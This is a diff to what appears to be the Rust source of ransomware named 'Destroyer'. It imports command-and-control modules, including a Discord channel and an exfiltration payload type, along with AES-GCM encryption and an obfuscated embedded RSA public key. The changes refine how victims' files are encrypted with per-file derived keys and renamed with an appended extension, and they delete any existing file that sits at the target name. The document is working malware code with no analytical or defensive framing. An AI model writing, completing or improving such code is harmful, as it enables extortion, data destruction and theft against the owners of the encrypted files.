@@ -8,15 +8,15 @@ use crate::C2::c2_manager::ExfilPayload;
 use crate::C2::discord::DiscordChannel;
 use crate::C2::fallback::{self, Fallback};
 
-use std::io::{Read, Seek, SeekFrom, Write};
-use rand::RngExt;
-use sha2::{Digest, Sha256};
-use std::path::{Path, PathBuf};
-use std::time::Duration;
 use aes_gcm::{
     Aes256Gcm, Nonce,
     aead::{Aead, KeyInit},
 };
+use rand::RngExt;
+use sha2::{Digest, Sha256};
+use std::io::{Read, Seek, SeekFrom, Write};
+use std::path::{Path, PathBuf};
+use std::time::Duration;
 
 // the generated rust file in the build where the public obfuscated public key exist
 include!(concat!(env!("OUT_DIR"), "/rsa_pub.rs"));
@@ -99,7 +99,7 @@ impl Destroyer {
     fn derive_file_key(&self, file: &Path, nonce: &[u8; 12]) -> [u8; 32] {
         let canonical = file
             .to_string_lossy()
-            .trim_end_matches(".destroyer")
+            .trim_end_matches(".destroyer") // "test.audit.destroyer" → "test.audit" ✅
             .to_lowercase();
 
         let mut hasher = Sha256::new();
@@ -172,12 +172,23 @@ impl Destroyer {
         }
 
         let key = self.derive_file_key(&file, nonce);
-        if let Err(_) = Self::apply_encryption(&file, &key, nonce, file_size, &encryption_mode) {
+        if let Err(_e) = Self::apply_encryption(&file, &key, nonce, file_size, &encryption_mode) {
             return;
         }
 
-        let new_path = file.with_extension(self.gen_file_extension.trim_start_matches('.'));
+        let mut new_path = file.clone();
+        let new_name = format!(
+            "{}.{}",
+            file.file_name().unwrap().to_string_lossy(),
+            self.gen_file_extension.trim_start_matches('.'),
+        );
+        new_path.set_file_name(new_name);
+
+        if new_path.exists() {
+            let _ = std::fs::remove_file(&new_path);
+        }
         let _ = std::fs::rename(&file, &new_path);
+
         self.counter.increment(file_size);
     }
 
